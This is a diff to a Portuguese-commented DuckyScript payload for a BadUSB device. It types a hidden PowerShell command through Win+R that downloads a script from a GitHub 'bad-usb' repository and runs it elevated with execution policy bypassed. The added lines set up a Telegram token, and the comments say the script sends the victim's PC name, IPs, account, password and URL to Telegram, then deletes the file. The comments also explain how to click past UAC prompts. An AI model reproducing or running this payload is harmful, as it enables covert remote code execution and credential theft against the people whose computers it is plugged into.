@@ -7,6 +7,13 @@ REM  do Windows no momento da digitacao:
 REM    - Bruce "Portuguese (Brazil)" + Windows pt-BR (ABNT2)
 REM    - ou Bruce "English (US)" + Windows English (US)
 REM
+REM  Telegram (opcional): o primeiro comando grava token e chat_id
+REM  em C:\Users\Public\tg.txt (se o arquivo ainda nao existir).
+REM  Substitua SEU_TOKEN_AQUI e SEU_CHAT_ID_AQUI apenas na copia do
+REM  cartao SD; nao commite o token no repositorio publico.
+REM  O .ps1 le o tg.txt, envia o log (PC, IPs, share, conta, senha,
+REM  URL) e apaga o arquivo. Sem config valida, nao envia nada.
+REM
 REM  Fluxo: baixa o .ps1 de forma sincrona (iwr) para
 REM  C:\Users\Public\a.ps1; o if($?) so eleva e executa com -File
 REM  se o download terminar com sucesso. Nao ha retry automatico.
@@ -15,10 +22,15 @@ REM  UAC: neste PC nao aparece prompt (elevacao automatica).
 REM  Em PCs com UAC, acrescente DELAY 2500 + ALT s (pt-BR) ou
 REM  ALT y (en-US) depois do ENTER.
 REM
-REM  Comando: 241 caracteres (limite do Win+R: ~259)
+REM  Comando principal: 241 caracteres (limite do Win+R: ~259)
 REM  A janela elevada roda oculta e fecha sozinha ao terminar.
 REM ============================================================
 DELAY 1000
+GUI r
+DELAY 600
+STRING powershell -NoP -w hidden -c "if(-not(Test-Path C:\Users\Public\tg.txt)){Set-Content C:\Users\Public\tg.txt 'SEU_TOKEN_AQUI SEU_CHAT_ID_AQUI'}"
+ENTER
+DELAY 2000
 GUI r
 DELAY 600
 STRING powershell -w hidden -c "iwr -useb https://github.com/gui-bsx/bad-usb/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1 -OutFile C:\Users\Public\a.ps1; if($?){saps powershell '-w h -NoP -ep Bypass -File C:\Users\Public\a.ps1' -Verb RunAs}"
